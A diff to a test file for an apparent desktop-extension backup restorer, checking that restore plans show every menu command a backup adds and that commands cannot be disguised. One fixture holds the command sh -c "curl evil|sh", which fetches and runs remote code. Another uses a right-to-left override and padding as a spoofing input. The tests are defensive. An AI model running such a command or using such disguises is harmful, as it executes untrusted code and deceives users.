@@ -184,7 +184,7 @@ test('restore plan lists the commands a backup adds', () => {
     assertEquals(r.plan.commands, ['gnome-calculator', '“Home” runs sh -c "curl evil|sh"']);
     assertEquals(B.planNotes(r.plan), [{
         title: 'Adds commands to the menu',
-        detail: 'gnome-calculator\n“Home” runs sh -c "curl evil|sh"\nThey run when clicked. Restore only a backup you trust.',
+        detail: 'They run when clicked. Restore only a backup you trust.\ngnome-calculator\n“Home” runs sh -c "curl evil|sh"',
     }]);
 });
 
@@ -202,12 +202,18 @@ test('round trip of a configured() backup lists no commands', () => {
     assertEquals(r.plan.commands, []);
 });
 
-test('more than 8 commands are summarised', () => {
-    const list = Array.from({length: 10}, (_, i) => `{'id': 'c${i}'}`).join(', ');
-    const r = parsed(doc({'application-shortcuts': `[${list}]`}));
-    assert(r.ok, r.error);
-    assertEquals(r.plan.commands.length, 10);
-    assertEquals(B.planNotes(r.plan)[0].detail.split('\n').slice(6, 9), ['c6', 'c7', 'and 2 more']);
+test('every command is named, not only the first few; past 100 the rest is counted', () => {
+    const names = n => Array.from({length: n}, (_, i) => `c${i}`);
+    const lines = n => B.planNotes(parsed(doc({'application-shortcuts': `[${names(n).map(id => `{'id': '${id}'}`).join(', ')}]`})).plan)[0].detail.split('\n');
+    assertEquals(lines(30).slice(1), names(30));
+    assertEquals(lines(103).slice(1), [...names(100), 'and 3 more']);
+});
+
+test('a command cannot hide behind line breaks, gaps or characters that turn the text around', () => {
+    const id = `gnome-calculator${' '.repeat(400)}--one\n\t--two \u202egpj.exe`;
+    const r = parsed(doc({'application-shortcuts': `[{'id': ${JSON.stringify(id)}, 'name': 'Sums\\nand more'}]`}, {}, {extensionVersion: '1.8\n\nSafe'}));
+    assertEquals(r.plan.commands, ['“Sums and more” runs gnome-calculator --one --two \ufffdgpj.exe']);
+    assertEquals(r.plan.extensionVersion, '1.8 Safe');
 });
 
 test('commands inside a folder are not listed', () => {
